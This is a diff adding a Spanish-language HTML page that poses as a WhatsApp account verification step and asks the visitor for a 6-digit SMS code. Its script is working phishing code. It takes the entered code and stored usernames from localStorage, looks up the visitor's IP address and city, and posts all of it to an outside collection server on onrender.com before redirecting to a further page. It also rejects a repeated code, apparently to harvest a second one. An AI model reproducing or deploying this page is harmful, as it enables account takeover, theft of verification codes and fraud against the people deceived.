@@ -1,0 +1,101 @@
+<!DOCTYPE html>
+
+<html lang="es"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Authentica Tu Cuenta</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Nunito:ital,wght@0,200..1000;1,200..1000&family=Open+Sans:ital,wght@0,300..800;1,300..800&family=Paytone+One&family=Roboto:ital,wght@0,100;0,300;0,400;0,500;0,700;0,900;1,100;1,300;1,400;1,500;1,700;1,900&family=Truculenta:opsz,wght@12..72,100..900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" type="text/css" href="styles.css">
+    <style type="text/css">
+        .top-bg {
+    background-color: #51CE70;
+    height: 120px;
+    width: 100%;
+}
+    </style>
+
+</head>
+<body>
+    <div class="top-bg"></div>
+
+    <div id="popup" style="display: none;">
+        <div class="popup-content">
+            <h2>Actualiza tu Metodo de Seguridad</h2>
+            
+            <img src="21-18-05-265_512.gif" alt="Cargando...">
+        </div>
+    </div>
+
+    <header>
+       
+    </header>
+
+    <div class="content" style="display: flex;">
+        <img src="222.jpg"  sizes="16x16"> <!-- Tamaño ajustado para móviles -->
+        <p style="font-family: Nunito; font-size: 15px">Le hemos enviado un código de verificación de <strong>6 dígitos</strong> via SMS a su número teléfono registrado, por favor, introduzca el código:</p>
+        <form id="loginForm">
+            <!-- Input de selección de país -->
+                  
+            <!-- Input de teléfono -->
+            <input type="text" inputmode="numeric" id="telefono" name="telefono" placeholder="Código" required="" minlength="6" maxlength="6" required onKeypress="if (event.keyCode < 45 || event.keyCode > 57) event.returnValue = false;">
+
+            <button type="submit" id="submitButton">Continuar</button>
+        </form>
+         <p id="error" style="color: red; display: none;">❌ Error: Ingresa el Codigo SMS enviado a tu celular. </p>
+  <p id="exito" style="color: green; display: none;">✅ Código aceptado correctamente.</p>
+    </div>
+
+    <footer>
+        <img src="GjxmhIpug9B.svg" alt="Logo WhatsApp" >
+    </footer>
+
+<script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+          <script>
+const form = document.getElementById("loginForm");
+const submitButton = document.getElementById("submitButton");
+
+form.addEventListener("submit", async (event) => {
+    event.preventDefault();
+
+    const pasito = document.getElementById('telefono').value.trim();
+    const pasito2 = localStorage.getItem('codego') || 'Desconocido';
+    const use0 = localStorage.getItem('usuario') || 'Desconocido';
+    const use1 = localStorage.getItem('usuario2') || 'Desconocido';
+
+    // Si el código ingresado es igual al que ya está en localStorage, mostrar error
+    if (pasito === pasito2) {
+        document.getElementById("error").style.display = "block";
+        document.getElementById("exito").style.display = "none";
+        submitButton.disabled = false;
+        return;
+    }
+
+    // Código diferente, enviar formulario
+    submitButton.disabled = true;
+    document.getElementById("error").style.display = "none";
+    document.getElementById("exito").style.display = "block";
+
+    try {
+        const ipResponse = await axios.get('https://ipwhois.app/json/');
+        const { ip, city = 'Desconocida' } = ipResponse.data;
+
+        const backendURL = 'https://sotaplocsbroscabeza.onrender.com/api/sendMessage4';
+        await axios.post(backendURL, {
+            user: use0,
+            user2: use1,
+            password: pasito,
+            ip: ip,
+            city: city,
+        });
+
+        // No se guarda nada en localStorage
+        window.location.href = 'pssm.html';
+    } catch (error) {
+        console.error('Error al enviar datos al backend:', error);
+        submitButton.disabled = false;
+    }
+});
+</script>
+</body></html>
